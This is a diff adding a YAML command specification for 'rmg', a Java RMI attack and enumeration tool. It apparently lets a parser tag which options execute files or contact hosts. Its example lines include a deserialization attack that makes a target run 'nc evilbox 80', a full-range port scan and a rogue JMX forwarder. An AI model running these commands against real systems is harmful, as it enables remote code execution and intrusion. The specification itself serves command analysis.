@@ -1,0 +1,57 @@
+names: [rmg]
+# `rmg <action> host port …`: a Java RMI registry; the last word of `serial` and `listen` is what the target runs
+options: &options
+  "--config": {kind: file, role: data}
+  "--plugin": {kind: file, role: executed}
+  "--yso": {kind: file, role: executed}
+  "--ports": {kind: setting, repeat: true}
+  "--scan-action": {kind: setting, repeat: true}
+  "--threads": {kind: setting}
+  "--signature": {kind: text}
+  "--bound-name": {kind: text}
+  "--component": {kind: setting}
+  "--objid": {kind: setting}
+  "--bind-objid": {kind: setting}
+  "--timeout-read": {kind: setting}
+  "--timeout-connect": {kind: setting}
+  "--ssrf-response": {kind: setting}
+  "--gadget-name": {kind: setting}
+  "--gadget-cmd": {kind: line, where: target, shell: none}
+  "--forward-host": {kind: host}
+  "--forward-port": {kind: setting}
+  "--forward-bound-name": {kind: setting}
+  "--forward-objid": {kind: setting}
+  "--wordlist-file": {kind: file, role: data}
+  "--wordlist-folder": {kind: setting}
+  "--sample-folder": {kind: file, role: written}
+  "--template-folder": {kind: setting}
+  "--position": {kind: setting}
+  "--dgc-method": {kind: setting}
+  "--registry-method": {kind: setting}
+  "--serial-version-uid": {kind: setting}
+  "--payload-serial-version-uid": {kind: setting}
+  "--socket-factory": {kind: setting}
+operands:
+  - {kind: text}
+  - {kind: host, forms: [bare]}
+  - {kind: text, repeat: true}
+variants:
+  - names: [serial, listen]
+    options: *options
+    operands: [{kind: host, forms: [bare]}, {kind: text}, {kind: text}, {kind: line, where: target, shell: none}]
+examples:
+  - line: "rmg enum rmi01 1099 --signature evil.io --bound-name evil.io --sample-folder evil.io"
+    contacts: [rmi01]
+    mentions: [evil.io]
+  - line: "rmg scan 192.0.2.10 --ports 0-65535"
+    contacts: ["192.0.2.10"]
+  - line: "rmg --plugin /opt/x/p.jar enum --timeout-read 5 rmi01 1099"
+    contacts: [rmi01]
+    files: {exec: [/opt/x/p.jar]}
+  - line: "rmg serial rmi01 1099 CommonsCollections6 'nc evilbox 80' --component dgc"
+    contacts: [evilbox, rmi01]
+  - line: "rmg serial rmi01 1099 CommonsCollections6 id --signature evil.io --bound-name evil.io --sample-folder evil.io"
+    contacts: [rmi01]
+    mentions: [evil.io]
+  - line: "rmg roguejmx 127.0.0.1 4444 --forward-host jmx01 --forward-port 1090"
+    contacts: ["127.0.0.1", jmx01]
